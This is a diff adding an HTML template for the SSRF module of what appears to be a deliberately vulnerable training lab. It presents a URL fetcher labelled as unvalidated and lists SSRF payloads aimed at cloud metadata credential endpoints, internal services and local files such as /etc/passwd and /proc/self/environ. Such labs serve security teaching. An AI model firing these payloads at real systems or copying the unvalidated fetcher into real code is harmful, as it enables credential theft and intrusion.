@@ -1,0 +1,51 @@
+{% extends "vulnerable/base.html" %}
+{% block title %}SSRF Lab — VulnLab{% endblock %}
+{% block content %}
+<div style="margin:2rem 0 1.5rem">
+  <div style="color:var(--dim);font-size:.75rem;letter-spacing:.15em;margin-bottom:.5rem">// VULNERABILITY MODULE 08</div>
+  <h1>SSRF LAB</h1>
+  <span class="vuln-badge">SERVER-SIDE REQUEST FORGERY</span>
+</div>
+<div class="grid-2" style="margin-bottom:1.5rem">
+  <div class="card">
+    <div class="card-header"><div class="dot dot-red"></div><span class="card-title">URL Fetcher — no validation</span></div>
+    <div class="card-body">
+      <form method="POST" action="/ssrf">
+        <div class="form-group"><label>URL TO FETCH (server will request this)</label>
+          <input type="text" name="url" value="{{ url }}" placeholder="http://169.254.169.254/latest/meta-data/"></div>
+        <button type="submit" class="btn btn-red">FETCH URL</button>
+      </form>
+      {% if error %}<div class="alert alert-amber" style="margin-top:1rem">{{ error }}</div>{% endif %}
+      {% if result %}
+      <hr><label>SERVER RESPONSE</label>
+      <div class="code-block red" style="max-height:300px;overflow-y:auto">{{ result }}</div>
+      {% endif %}
+    </div>
+  </div>
+  <div class="card">
+    <div class="card-header"><span class="card-title">SSRF Target Payloads</span></div>
+    <div class="card-body">
+      <h3>Cloud Metadata Endpoints</h3>
+      <div class="code-block red" style="font-size:.75rem"># AWS EC2 Metadata (IMDSv1):
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+# GCP Metadata:
+http://metadata.google.internal/computeMetadata/v1/
+
+# Azure IMDS:
+http://169.254.169.254/metadata/instance?api-version=2021-02-01</div>
+      <h3>Internal Network Probing</h3>
+      <div class="code-block red" style="font-size:.75rem"># Internal services:
+http://localhost:5000/config    ← own config
+http://localhost:6379/          ← Redis
+http://localhost:5432/          ← PostgreSQL
+http://10.0.0.1/admin           ← internal router
+
+# File read (if file:// allowed):
+file:///etc/passwd
+file:///proc/self/environ</div>
+    </div>
+  </div>
+</div>
+{% endblock %}
